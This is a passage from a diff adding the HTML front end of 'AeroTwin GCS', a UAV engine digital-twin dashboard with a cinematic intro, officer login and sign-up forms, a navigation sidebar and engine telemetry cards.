@@ -1,0 +1,1827 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-Content-Type-Options" content="nosniff">
+    <meta name="referrer" content="strict-origin-when-cross-origin">
+    <meta http-equiv="X-XSS-Protection" content="1; mode=block">
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Cpolygon points='32,6 58,54 32,42 6,54' fill='%2300d4ff'/%3E%3C/svg%3E">
+    <title>AeroTwin GCS | AI-Enabled Real-Time Digital Twin System for MALE UAV Engines (Aero-Piston)</title>
+    <link rel="stylesheet" href="css/style.css">
+    <link rel="stylesheet" href="css/intro_login.css">
+    <link rel="stylesheet" href="css/sih_innovations.css">
+</head>
+<body>
+
+    <!-- ====================================================================
+         0A. 4-STAGE CINEMATIC STARTUP & SYSTEM INITIALIZATION OVERLAY
+         (Matches User Reference Storyboard Panels 1, 2, 3, and 4)
+         ==================================================================== -->
+    <div class="cinematic-boot-overlay" id="cinematicBootOverlay">
+        <canvas id="bootStarfieldCanvas"></canvas>
+
+        <!-- Top Interactive Stage Selector & Skip Bar -->
+        <div class="boot-top-hud">
+            <div style="display:flex; align-items:center; gap:10px; font-family:'Orbitron',sans-serif; font-size:12px; color:#00f0ff; letter-spacing:2px;">
+                <span>⚡ CODECREW // TWIN GCS SYSTEM INITIALIZATION</span>
+            </div>
+
+            <div class="boot-stage-pills">
+                <span class="boot-stage-pill active" id="bootStagePill1" onclick="jumpToBootStage(1)">01 • CODECREW HORIZON</span>
+                <span class="boot-stage-pill" id="bootStagePill2" onclick="jumpToBootStage(2)">02 • LOADING MODULES</span>
+                <span class="boot-stage-pill" id="bootStagePill3" onclick="jumpToBootStage(3)">03 • TWIN GCS HANGAR</span>
+                <span class="boot-stage-pill" id="bootStagePill4" onclick="jumpToBootStage(4)">04 • ENGINE DIGITAL TWIN</span>
+            </div>
+
+            <div style="display:flex; align-items:center; gap:10px;">
+                <button class="boot-skip-btn" id="bootPauseBtn" onclick="toggleBootPause()">⏸ PAUSE STAGE</button>
+                <button class="boot-skip-btn" onclick="transitionBootToLogin()">SKIP TO LOGIN ⏭</button>
+            </div>
+        </div>
+
+        <!-- 4 Fullscreen Stage Slides -->
+        <div class="boot-stages-viewport">
+
+            <!-- PANEL 1 (0% - 26%): CODECREW ORBITAL SUNRISE -->
+            <div class="boot-stage-slide active" id="bootStageSlide1">
+                <div class="stage1-bg"></div>
+                <div class="stage1-horizon-flare"></div>
+
+                <div class="codecrew-hero-center">
+                    <!-- Glowing Cyan Delta 'A' Emblem -->
+                    <svg class="codecrew-delta-svg" viewBox="0 0 120 110" fill="none">
+                        <defs>
+                            <linearGradient id="ccDeltaGrad" x1="0" y1="0" x2="120" y2="110" gradientUnits="userSpaceOnUse">
+                                <stop offset="0%" stop-color="#7df9ff"/>
+                                <stop offset="50%" stop-color="#00d4ff"/>
+                                <stop offset="100%" stop-color="#0052d4"/>
+                            </linearGradient>
+                        </defs>
+                        <path d="M60 8 L112 96 L88 96 L60 46 L32 96 L8 96 Z" fill="url(#ccDeltaGrad)"/>
+                        <path d="M60 32 L92 88 L42 88 L50 74 L70 74 L60 56 Z" fill="#00f0ff"/>
+                        <polygon points="60,62 72,84 48,84" fill="#020818"/>
+                    </svg>
+
+                    <div class="codecrew-main-title">CODECREW</div>
+                    <div class="codecrew-subtitle">INNOVATING BEYOND BOUNDARIES</div>
+
+                    <div class="codecrew-pillars-row">
+                        <span>IDEA</span><span class="sep">|</span>
+                        <span>INNOVATION</span><span class="sep">|</span>
+                        <span>TECHNOLOGY</span><span class="sep">|</span>
+                        <span>IMPACT</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- PANEL 2 (26% - 64%): LOADING MODULES & 3D HOLOGRAPHIC BLUEPRINTS -->
+            <div class="boot-stage-slide" id="bootStageSlide2">
+                <div class="stage2-split-container">
+                    <!-- Left: 7 Sequential Modules Checklist -->
+                    <div class="loading-modules-panel">
+                        <div class="loading-modules-heading">LOADING MODULES</div>
+                        <div class="module-check-list">
+                            <div class="module-check-row done" id="bootModRow0">
+                                <div class="mod-left"><span class="mod-icon-box">✈️</span><span>UAV Systems</span></div>
+                                <div class="mod-status-ind" id="bootModInd0">✔</div>
+                            </div>
+                            <div class="module-check-row done" id="bootModRow1">
+                                <div class="mod-left"><span class="mod-icon-box">⚙️</span><span>Engine Digital Twin</span></div>
+                                <div class="mod-status-ind" id="bootModInd1">✔</div>
+                            </div>
+                            <div class="module-check-row done" id="bootModRow2">
+                                <div class="mod-left"><span class="mod-icon-box">📡</span><span>Sensor Integration</span></div>
+                                <div class="mod-status-ind" id="bootModInd2">✔</div>
+                            </div>
+                            <div class="module-check-row active-loading" id="bootModRow3">
+                                <div class="mod-left"><span class="mod-icon-box">🧠</span><span>AI Fault Prediction</span></div>
+                                <div class="mod-status-ind" id="bootModInd3"></div>
+                            </div>
+                            <div class="module-check-row" id="bootModRow4">
+                                <div class="mod-left"><span class="mod-icon-box">📈</span><span>Live Telemetry</span></div>
+                                <div class="mod-status-ind" id="bootModInd4"></div>
+                            </div>
+                            <div class="module-check-row" id="bootModRow5">
+                                <div class="mod-left"><span class="mod-icon-box">🧭</span><span>Mission Analytics</span></div>
+                                <div class="mod-status-ind" id="bootModInd5"></div>
+                            </div>
+                            <div class="module-check-row" id="bootModRow6">
+                                <div class="mod-left"><span class="mod-icon-box">🛡️</span><span>Security Protocols</span></div>
+                                <div class="mod-status-ind" id="bootModInd6"></div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Right: Holographic Wireframe UAV + Holographic Engine -->
+                    <div class="stage2-holograms-col">
+                        <div class="holo-blueprint-card">
+                            <div class="holo-scan-laser"></div>
+                            <img src="assets/uav_xray_external.jpg" alt="MALE UAV Holographic Blueprint">
+                            <span class="holo-tag-label">AIRFRAME CAD: DRDO TAPAS BH-201 MALE UAV</span>
+                        </div>
+                        <div class="holo-blueprint-card">
+                            <div class="holo-scan-laser" style="animation-delay: 1.1s;"></div>
+                            <img src="assets/engine_xray_internal.jpg" alt="Aero-Piston Engine Holographic Blueprint">
+                            <span class="holo-tag-label">PROPULSION TWIN: ROTAX 914 F TURBO 4-CYL BOXER</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- PANEL 3 (64% - 84%): TWIN GCS HANGAR REVEAL -->
+            <div class="boot-stage-slide" id="bootStageSlide3">
+                <div class="stage3-bg"></div>
+                <div class="stage3-content-wrap">
+                    <div class="twingcs-hero-title">
+                        <span class="white-part">TWIN </span><span class="cyan-part">GCS</span>
+                    </div>
+                    <div class="twingcs-hero-sub1">AI-Enabled Real-Time Digital Twin System</div>
+                    <div class="twingcs-hero-sub2">for Health Monitoring and Fault Prediction of MALE UAV Engines (Aero-Piston)</div>
+
+                    <div class="powered-by-box">
+                        <span class="lbl">Powered by</span>
+                        <span class="brand">CODECREW</span>
+                        <span class="powered-chevrons">&gt;&gt;&gt;</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- PANEL 4 (84% - 100%): PHOTOREALISTIC ENGINE DIGITAL TWIN & 4 PILLARS -->
+            <div class="boot-stage-slide" id="bootStageSlide4">
+                <div class="stage4-engine-arena">
+                    <div class="stage4-hud-ring"></div>
+
+                    <!-- 4 Corner Capability Nodes matching Reference Panel 4 -->
+                    <div class="stage4-feature-node top-left">
+                        <div class="feat-node-icon">📊</div>
+                        <div class="feat-node-text">REAL-TIME<br>MONITORING</div>
+                    </div>
+
+                    <div class="stage4-feature-node top-right">
+                        <div class="feat-node-icon">🧠</div>
+                        <div class="feat-node-text">AI<br>PREDICTION</div>
+                    </div>
+
+                    <div class="stage4-feature-node bottom-left">
+                        <div class="feat-node-icon">🧊</div>
+                        <div class="feat-node-text">DIGITAL<br>TWIN</div>
+                    </div>
+
+                    <div class="stage4-feature-node bottom-right">
+                        <div class="feat-node-icon">🛡️</div>
+                        <div class="feat-node-text">HIGHER<br>RELIABILITY</div>
+                    </div>
+
+                    <!-- Center Photorealistic Engine + Live Intake/Exhaust Particle Stream -->
+                    <div class="stage4-engine-img-wrap">
+                        <img src="assets/engine_photorealistic_twin.jpg" alt="Photorealistic 3D Aero-Piston Engine Twin">
+                        <canvas id="stage4EngineParticleCanvas" width="650" height="360" style="position:absolute; inset:0; pointer-events:none;"></canvas>
+                    </div>
+
+                    <div class="stage4-bottom-motto">PREVENT TODAY &nbsp;|&nbsp; SAFER SKIES TOMORROW</div>
+                </div>
+            </div>
+
+        </div>
+
+        <!-- Bottom Progress Bar (12% -> 58% -> 100%) -->
+        <div class="boot-bottom-progress-area">
+            <div class="boot-progress-row">
+                <div class="boot-progress-track">
+                    <div class="boot-progress-fill" id="bootProgressFill"></div>
+                </div>
+                <div class="boot-progress-pct" id="bootProgressPct">0%</div>
+            </div>
+            <div class="boot-status-caption" id="bootStatusCaption">INITIALIZING CODECREW SYSTEMS...</div>
+        </div>
+    </div>
+
+    <!-- ====================================================================
+         0B. CLEAN LOGIN + SIGN UP + LIVE WEBCAM FACE ID SCANNER PORTAL
+         (Starts hidden behind the 4-stage boot animation; opens at 100%)
+         ==================================================================== -->
+    <div class="tactical-login-overlay hidden-overlay" id="tacticalLoginOverlay">
+        <canvas id="loginHudCanvas"></canvas>
+
+        <!-- Login Top Bar (Option-3 Obsidian Gold Header Parity) -->
+        <div class="login-top-bar">
+            <div class="login-brand-cluster">
+                <svg width="32" height="30" viewBox="0 0 120 110" fill="none" style="flex-shrink:0;">
+                    <path d="M60 8 L112 96 L88 96 L60 46 L32 96 L8 96 Z" fill="#f5b742"/>
+                    <path d="M60 32 L92 88 L42 88 L50 74 L70 74 L60 56 Z" fill="#ebd083"/>
+                </svg>
+                <div class="login-brand-inline">
+                    <div class="login-portal-heading">
+                        AEROTWIN <span style="color:#f5b742;">GCS</span>
+                    </div>
+                    <span class="opt3-spec-pill">ROTAX 914 F // TAPAS BH-201</span>
+                </div>
+            </div>
+
+            <div class="login-security-badges">
+                <span class="sec-pill green"><span class="pulse-dot"></span> ENCLAVE SECURED</span>
+                <button class="boot-skip-btn login-intro-btn" type="button" onclick="startCinematicBootSequence()">🎬 REPLAY INTRO</button>
+            </div>
+        </div>
+
+        <!-- Centered Option-3 Obsidian Glass Portal -->
+        <div class="auth-portal-wrapper">
+
+            <!-- Segmented Pill Tabs -->
+            <div class="auth-mode-tabs" id="authModeTabsTrack" data-mode="login">
+                <span class="auth-tab-glider" aria-hidden="true"></span>
+                <button type="button" class="auth-tab-btn active" id="tabBtnLogin" onclick="switchAuthTab('login')">
+                    <span>🔐</span>
+                    <span>OFFICER LOGIN</span>
+                </button>
+                <button type="button" class="auth-tab-btn" id="tabBtnSignup" onclick="switchAuthTab('signup')">
+                    <span>📝</span>
+                    <span>CREATE ACCOUNT</span>
+                </button>
+            </div>
+
+            <div class="auth-body-grid">
+                <div class="auth-forms-column centered-auth-column">
+
+                <div class="auth-status-banner" id="authStatusBanner" role="status" aria-live="polite"></div>
+
+                <!-- PANE 1: LOGIN FORM -->
+                <form class="auth-form-pane pane-entering" id="loginFormPane" onsubmit="handleLoginSubmit(event)">
+                    <div>
+                        <div class="auth-pane-title">
+                            <h2>Officer Sign In</h2>
+                        </div>
+
+                        <div class="clean-form-grid">
+                            <div class="clean-input-group full-width">
+                                <label>
+                                    <span>Officer ID / Email *</span>
+                                </label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">👤</span>
+                                    <input type="text" id="loginUsername" placeholder="Username, Email or Service ID" required autocomplete="off">
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group full-width">
+                                <label style="display:flex; justify-content:space-between; align-items:center;">
+                                    <span>Password *</span>
+                                    <button type="button" class="auth-link-btn" style="font-size:11px;" onclick="openForgotPasswordPane()">Forgot Password?</button>
+                                </label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🔑</span>
+                                    <input type="password" id="loginPassword" placeholder="Enter Password" required autocomplete="current-password">
+                                    <button type="button" class="pwd-eye-btn" onclick="togglePasswordVisibility('loginPassword', this)">👁️</button>
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group full-width" style="flex-direction:row; align-items:center; justify-content:space-between; gap:10px;">
+                                <label class="auth-remember-label">
+                                    <input type="checkbox" id="loginRememberMe" checked class="auth-remember-checkbox">
+                                    <span>Keep me signed in</span>
+                                </label>
+                            </div>
+                        </div>
+
+                        <div id="loginAttemptNotice" style="display:none; padding:8px 12px; border-radius:6px; font-family:var(--font-mono); font-size:11px; margin-top:10px;"></div>
+                    </div>
+
+                    <div class="auth-actions-foot">
+                        <button type="submit" class="auth-primary-btn" id="btnLoginSubmit">
+                            <span>🔐</span>
+                            <span>SIGN IN TO GCS</span>
+                        </button>
+
+                        <div class="auth-secondary-row">
+                            <span>New Officer? <button type="button" class="auth-link-btn" onclick="switchAuthTab('signup')">Create Account →</button></span>
+                        </div>
+                    </div>
+                </form>
+
+                <!-- PANE 2: FORGOT PASSWORD -->
+                <form class="auth-form-pane hidden-pane" id="forgotPasswordFormPane" onsubmit="handleForgotPasswordSubmit(event)">
+                    <div>
+                        <div class="auth-pane-title">
+                            <h2>Reset Password</h2>
+                        </div>
+
+                        <div id="forgotStep1Grid" class="clean-form-grid">
+                            <div class="clean-input-group full-width">
+                                <label><span>Registered Email *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">📧</span>
+                                    <input type="email" id="forgotEmail" placeholder="officer@drdo.gov.in" required>
+                                </div>
+                            </div>
+                            <div class="clean-input-group full-width">
+                                <label><span>Service ID *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🎖️</span>
+                                    <input type="text" id="forgotServiceId" placeholder="IAF-DRDO-26054" required>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div id="forgotStep2Grid" class="clean-form-grid" style="display:none; margin-top:10px;">
+                            <div class="clean-input-group full-width">
+                                <label><span style="color:#f5b742;">6-Digit OTP *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🔢</span>
+                                    <input type="text" id="forgotOtp" placeholder="Enter 6-digit OTP" maxlength="6">
+                                </div>
+                            </div>
+                            <div class="clean-input-group full-width">
+                                <label><span style="color:#2ceaa3;">New Password *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🔒</span>
+                                    <input type="password" id="forgotNewPwd" placeholder="8+ chars, upper, digit, symbol">
+                                    <button type="button" class="pwd-eye-btn" onclick="togglePasswordVisibility('forgotNewPwd', this)">👁️</button>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="auth-actions-foot">
+                        <button type="submit" class="auth-primary-btn" id="btnForgotSubmit">
+                            <span>📩</span>
+                            <span>SEND RESET OTP</span>
+                        </button>
+
+                        <div class="auth-secondary-row">
+                            <button type="button" class="auth-link-btn" onclick="switchAuthTab('login')">← Back to Sign In</button>
+                        </div>
+                    </div>
+                </form>
+
+                <!-- PANE 3: SIGN UP FORM -->
+                <form class="auth-form-pane hidden-pane" id="signupFormPane" onsubmit="handleSignupSubmit(event)">
+                    <div>
+                        <div class="auth-pane-title">
+                            <h2>Create Account</h2>
+                        </div>
+
+                        <div class="clean-form-grid">
+                            <div class="clean-input-group">
+                                <label><span>Full Name *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">👨‍✈️</span>
+                                    <input type="text" id="signupFullName" placeholder="Capt. Aman Verma" required>
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group">
+                                <label><span>Username / Email *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">📧</span>
+                                    <input type="text" id="signupUsername" placeholder="aman@drdo.gov.in" required>
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group">
+                                <label><span>Mobile *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">📱</span>
+                                    <input type="tel" id="signupMobile" placeholder="+91 98765 43210" required>
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group">
+                                <label><span>Role *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🎖️</span>
+                                    <select id="signupRole">
+                                        <option value="Ground Control Station Operator">Ground Control Station Operator</option>
+                                        <option value="Propulsion Digital Twin Engineer">Propulsion Digital Twin Engineer</option>
+                                        <option value="AI & PINN Diagnostics Analyst">AI &amp; PINN Diagnostics Analyst</option>
+                                        <option value="Cadet Flight Observer">Cadet Flight Observer</option>
+                                    </select>
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group">
+                                <label><span>Password *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🔒</span>
+                                    <input type="password" id="signupPassword" placeholder="8+ chars, upper, symbol" required>
+                                    <button type="button" class="pwd-eye-btn" onclick="togglePasswordVisibility('signupPassword', this)">👁️</button>
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group">
+                                <label><span>Confirm Password *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🔒</span>
+                                    <input type="password" id="signupConfirmPassword" placeholder="Confirm Password" required>
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group full-width">
+                                <label style="display:flex; justify-content:space-between; align-items:center;">
+                                    <span>2FA PIN (4-Digit) *</span>
+                                    <button type="button" class="auth-link-btn" style="font-size:10.5px; font-weight:700;" onclick="generateRandomSignupPin()">🎲 Generate PIN</button>
+                                </label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🛡️</span>
+                                    <input type="text" id="signupBadgePin" placeholder="4-digit PIN (e.g. 7412)" maxlength="6" style="font-family:var(--font-mono); letter-spacing:2px;">
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="privacy-consent-box">
+                            <label class="privacy-consent-label" for="signupPrivacyConsent">
+                                <input type="checkbox" id="signupPrivacyConsent" class="privacy-consent-checkbox" required>
+                                <span class="privacy-consent-text">
+                                    I agree to the
+                                    <button type="button" class="auth-link-btn inline-legal-link" onclick="openPrivacyPolicyModal('policy')">Privacy Policy</button>
+                                    &amp;
+                                    <button type="button" class="auth-link-btn inline-legal-link" onclick="openPrivacyPolicyModal('statement')">Privacy Statement</button>.
+                                    I consent to storing my Name, Username/Email, Mobile, Role, Service ID, encrypted salted password hash (never plaintext), 2FA PIN &amp; security audit logs solely for enclave authentication.
+                                </span>
+                            </label>
+                        </div>
+                    </div>
+
+                    <div class="auth-actions-foot">
+                        <button type="submit" class="auth-primary-btn green-btn" id="btnSignupSubmit">
+                            <span>✅</span>
+                            <span>CREATE ACCOUNT</span>
+                        </button>
+
+                        <div class="auth-secondary-row">
+                            <span>Already registered? <button type="button" class="auth-link-btn" onclick="switchAuthTab('login')">← Sign In</button></span>
+                        </div>
+                    </div>
+                </form>
+
+                <!-- PANE 4: ACCOUNT ACTIVATION -->
+                <form class="auth-form-pane hidden-pane" id="verifyAccountFormPane" onsubmit="handleAccountVerificationSubmit(event)">
+                    <div>
+                        <div class="auth-pane-title">
+                            <h2>Verify Account</h2>
+                        </div>
+
+                        <div class="clean-form-grid">
+                            <div class="clean-input-group full-width">
+                                <label><span>Officer ID *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">👤</span>
+                                    <input type="text" id="verifyAccountUsername" placeholder="cadet_sharma" required readonly style="color:#f5b742;">
+                                </div>
+                            </div>
+
+                            <div class="clean-input-group full-width">
+                                <label><span style="color:#f5b742;">6-Digit Code *</span></label>
+                                <div class="clean-input-box">
+                                    <span class="i-icon">🛡️</span>
+                                    <input type="text" id="verifyAccountCode" placeholder="Enter 6-digit code" maxlength="6" required style="font-family:var(--font-mono); font-size:16px; letter-spacing:4px; text-align:center;">
+                                </div>
+                            </div>
+                        </div>
+
+                        <div id="verifyAccountNotice" style="display:none; padding:8px 12px; border-radius:6px; font-family:var(--font-mono); font-size:11px; margin-top:8px;"></div>
+                    </div>
+
+                    <div class="auth-actions-foot">
+                        <button type="submit" class="auth-primary-btn green-btn" id="btnVerifyAccountSubmit">
+                            <span>✅</span>
+                            <span>VERIFY &amp; ACTIVATE</span>
+                        </button>
+
+                        <div class="auth-secondary-row">
+                            <button type="button" class="auth-link-btn" onclick="switchAuthTab('login')">← Back to Sign In</button>
+                        </div>
+                    </div>
+                </form>
+
+                </div> <!-- end auth-forms-column -->
+            </div> <!-- end auth-body-grid -->
+
+            <div class="auth-legal-footer">
+                <button type="button" class="auth-link-btn" onclick="openPrivacyPolicyModal('policy')">Privacy Policy</button>
+                <span class="legal-dot">•</span>
+                <button type="button" class="auth-link-btn" onclick="openPrivacyPolicyModal('statement')">Privacy Statement</button>
+                <span class="legal-dot">•</span>
+                <span class="legal-badge">Zero Tracking · Self-Service Delete</span>
+            </div>
+        </div> <!-- end auth-portal-wrapper -->
+    </div> <!-- end tacticalLoginOverlay -->
+
+    <!-- ====================================================================
+         1. TOP HEADER NAVBAR (Hidden until Officer Authentication succeeds)
+         ==================================================================== -->
+    <header class="gcs-top-header gcs-locked" id="gcsTopHeader" aria-hidden="true">
+        <!-- LEFT-COLLAPSE BRAND -->
+        <div class="header-brand-left">
+            <button type="button" id="sidebarToggleBtn" class="sidebar-toggle-btn" onclick="toggleGcsSidebar()" title="Collapse / Expand Navigation Sidebar" aria-label="Toggle Navigation Sidebar" aria-expanded="true">
+                <span class="sb-toggle-bars"><span></span><span></span><span></span></span>
+            </button>
+            <div class="uav-crest-box" style="border-right:none; padding-right:2px;">
+                <svg class="uav-crest-svg" viewBox="0 0 120 44" fill="none">
+                    <path d="M60 10 L114 23 L114 27 L65 22 L63 36 L75 40 L75 42 L60 39 L45 42 L45 40 L57 36 L55 22 L6 27 L6 23 L60 10 Z" fill="url(#uavGoldGrad)" stroke="#f5b742" stroke-width="1.2"/>
+                    <ellipse cx="60" cy="12" rx="4.5" ry="6.5" fill="#fef3c7" stroke="#f5b742" stroke-width="1"/>
+                    <defs>
+                        <linearGradient id="uavGoldGrad" x1="0" y1="0" x2="120" y2="44" gradientUnits="userSpaceOnUse">
+                            <stop offset="0%" stop-color="#f5b742"/>
+                            <stop offset="50%" stop-color="#fef3c7"/>
+                            <stop offset="100%" stop-color="#d97706"/>
+                        </linearGradient>
+                    </defs>
+                </svg>
+            </div>
+            <div class="brand-titles" style="flex-direction:row; align-items:center; gap:10px;">
+                <h1 class="brand-h1">AEROTWIN <span class="gcs-cyan">GCS</span></h1>
+                <span class="opt3-spec-pill" title="Male UAV Engine Digital Twin">ROTAX 914 F // TAPAS BH-201</span>
+            </div>
+        </div>
+
+        <!-- Hidden Compatibility Clock/Emblem Info + Option 3 Clean Status Bar -->
+        <div class="header-status-right">
+            <div class="clock-box" style="display:none;">
+                <div id="headerDateTime">Mon, 08 Sep 2026 | 14:32:18 IST</div>
+                <div class="motto-quote">"Predict Today, Prevent Tomorrow"</div>
+            </div>
+            <div class="live-pill-badge" id="hdrLiveStreamBadge" title="Telemetry Stream Heartbeat">
+                <span class="pulse-dot"></span>
+                <span id="hdrLiveBadgeText">LIVE · 4Hz</span>
+            </div>
+            <div class="opt3-drdo-badge" title="Defence Research &amp; Development Organisation // Ministry of Defence">
+                DRDO // VRDE
+            </div>
+            <button class="btn-voice-copilot" id="voiceCopilotBtn" onclick="toggleVoiceCoPilot()" title="Toggle NATO Voice AI Co-Pilot">
+                🎙️ OFF
+            </button>
+            <button class="btn-voice-copilot opt3-officer-chip" id="headerCommanderBadge" onclick="openOfficerProfilePage()" title="Officer Profile &amp; Governance">
+                👨‍✈️ <span id="headerOfficerName">Wg. Cdr. R. Rathore</span>
+            </button>
+            <button class="btn-voice-copilot" onclick="startCinematicBootSequence()" title="Replay 4-Stage Cinematic Intro">
+                🎬 INTRO
+            </button>
+        </div>
+    </header>
+
+    <!-- ====================================================================
+         2. MAIN WORKSPACE (LEFT SIDEBAR + DASHBOARD CONTENT, Locked before Auth)
+         ==================================================================== -->
+    <div class="gcs-workspace gcs-locked" id="gcsMainWorkspace" aria-hidden="true">
+
+        <!-- LEFT NAVIGATION SIDEBAR -->
+        <aside class="gcs-sidebar" id="gcsSidebar">
+            <ul class="nav-menu">
+                <li class="nav-item active" style="--stagger-i:0" title="Dashboard" onclick="switchNavSection(this, 'dashboard')">
+                    <span class="nav-icon">🏠</span>
+                    <span class="nav-label">Dashboard</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:1" title="Digital Twin" onclick="switchNavSection(this, 'digital-twin')">
+                    <span class="nav-icon">🧬</span>
+                    <span class="nav-label">Digital Twin</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:2" title="Engine Health" onclick="switchNavSection(this, 'engine-health')">
+                    <span class="nav-icon">⚙️</span>
+                    <span class="nav-label">Engine Health</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:3" title="Live Telemetry" onclick="switchNavSection(this, 'live-telemetry')">
+                    <span class="nav-icon">📡</span>
+                    <span class="nav-label">Live Telemetry</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:4" title="AI Predictions" onclick="switchNavSection(this, 'ai-predictions')">
+                    <span class="nav-icon">🧠</span>
+                    <span class="nav-label">AI Predictions</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:5" title="Mission View" onclick="switchNavSection(this, 'mission-view')">
+                    <span class="nav-icon">🗺️</span>
+                    <span class="nav-label">Mission View</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:6" title="Alerts & Logs" onclick="switchNavSection(this, 'alerts-logs')">
+                    <span class="nav-icon">📋</span>
+                    <span class="nav-label">Alerts &amp; Logs</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:7" title="Reports" onclick="switchNavSection(this, 'reports')">
+                    <span class="nav-icon">📄</span>
+                    <span class="nav-label">Reports</span>
+                </li>
+                <li class="nav-item" style="--stagger-i:8" title="Settings" onclick="switchNavSection(this, 'settings')">
+                    <span class="nav-icon">🔧</span>
+                    <span class="nav-label">Settings</span>
+                </li>
+                <li class="nav-item nav-sih-item" style="--stagger-i:9" title="Innovations &amp; Defense" onclick="switchNavSection(this, 'sih-innovations')">
+                    <span class="nav-icon">🛡️</span>
+                    <span class="nav-label nav-sih-label">Defense Hub</span>
+                </li>
+            </ul>
+
+            <!-- Bottom Left Profile Action Button (Opens Dedicated Officer Profile Workspace Page) -->
+            <div class="sidebar-bottom-action">
+                <button type="button" id="sidebarProfileBtn" class="sidebar-profile-action-btn" onclick="openOfficerProfilePage()" title="Open Officer Profile, Station Address, Password &amp; Account Deletion">
+                    <span class="p-btn-icon">👤</span>
+                    <span class="p-btn-text" id="sidebarOfficerBtnLabel">Officer Profile</span>
+                    <span class="p-btn-badge">DEFCON-1</span>
+                </button>
+            </div>
+        </aside>
+
+        <!-- MAIN BOARD -->
+        <main class="gcs-main-board">
+
+            <!-- ============================================================
+                 ROW 1: 5 LIVE-ANIMATED CARBON-GOLD KPI TELEMETRY CARDS
+                 ============================================================ -->
+            <section class="top-gauges-ribbon opt3-kpi-strip">
+                <!-- 1. Engine RPM + Live Canvas Sparkline -->
+                <div class="gauge-dial-card opt3-kpi-card" title="Click to focus Crankshaft &amp; Gear Reduction" onclick="setDashboardHoloFocus('core')">
+                    <div class="opt3-kpi-top">
+                        <span class="gauge-name">ENGINE RPM</span>
+                        <span class="opt3-delta-chip" id="deltaRPM">±0 rpm</span>
+                    </div>
+                    <div class="opt3-kpi-main">
+                        <div class="gauge-readout"><span id="valRPM">2,460</span> <span class="gauge-unit">RPM</span></div>
+                        <canvas id="kpiSparkRPM" class="opt3-kpi-canvas" width="96" height="30"></canvas>
+                    </div>
+                </div>
+
+                <!-- 2. EGT Exhaust + Live Radial Ring -->
+                <div class="gauge-dial-card opt3-kpi-card opt3-kpi-flex" title="Click to focus Exhaust Headers &amp; Turbine" onclick="setDashboardHoloFocus('exhaust')">
+                    <div class="gauge-meta">
+                        <div style="display:flex; align-items:center; gap:6px;">
+                            <span class="gauge-name">EGT EXHAUST</span>
+                            <span class="opt3-delta-chip warm" id="tagKpiEgt">NOM</span>
+                        </div>
+                        <span class="gauge-readout"><span id="valEGT">685</span> <span class="gauge-unit">°C</span></span>
+                    </div>
+                    <div class="radial-svg-wrap">
+                        <svg viewBox="0 0 46 46">
+                            <circle class="track" cx="23" cy="23" r="19"/>
+                            <circle class="fill" id="dialRingEGT" cx="23" cy="23" r="19" stroke="#ff6338" stroke-dasharray="119.4" stroke-dashoffset="30"/>
+                        </svg>
+                        <div class="dial-center-icon" style="color:#ff6338;">🔥</div>
+                    </div>
+                </div>
+
+                <!-- 3. Oil Pressure + Live Pulse Waveform -->
+                <div class="gauge-dial-card opt3-kpi-card" title="Inspect Dry-Sump Lubrication Circuit" onclick="inspectEngineSubsystem('OIL_SYSTEM')">
+                    <div class="opt3-kpi-top">
+                        <span class="gauge-name">OIL PRESSURE</span>
+                        <span class="opt3-delta-chip mint" id="tagKpiOil">3.2–3.5b</span>
+                    </div>
+                    <div class="opt3-kpi-main">
+                        <div class="gauge-readout"><span id="valOilPress">3.2</span> <span class="gauge-unit">bar</span></div>
+                        <div class="opt3-oil-viz-col">
+                            <canvas id="kpiSparkOil" class="opt3-kpi-canvas-sm" width="84" height="18"></canvas>
+                            <div class="opt3-mint-bar" style="width:84px; height:8px; padding:1px;"><div class="opt3-mint-fill" id="opt3OilBar"></div></div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- 4. Cylinder Head Temp + Live 4-Cylinder Micro-Bar Chart -->
+                <div class="gauge-dial-card opt3-kpi-card" title="Click to inspect 4-Cylinder Boxer Matrix" onclick="openPINNDeepAnalysisModal()">
+                    <div class="opt3-kpi-top">
+                        <span class="gauge-name">CYLINDER HEAD</span>
+                        <span class="opt3-sub-stat">Fuel <strong id="valFuelFlow">28.5</strong> kg/h</span>
+                    </div>
